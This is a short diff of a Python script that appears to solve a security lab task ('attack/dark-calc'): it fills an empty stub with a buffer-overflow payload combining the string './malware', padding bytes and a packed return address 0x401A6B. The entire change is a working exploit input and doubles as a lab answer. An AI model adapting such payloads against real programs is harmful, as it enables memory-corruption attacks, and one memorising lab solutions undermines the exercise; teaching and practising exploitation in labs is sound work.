@@ -1,10 +1,6 @@
-#!/usr/bin/env python3
-"""Task 1: build the payload for attack/dark-calc.
-
-TODO: replace the empty payload with the bytes required by the lab.
-"""
+import struct
 import sys
 
-payload = b""
+payload = b"./malware\x00" + b"A" * 14 + struct.pack("<Q", 0x401A6B)
 
 sys.stdout.buffer.write(payload)
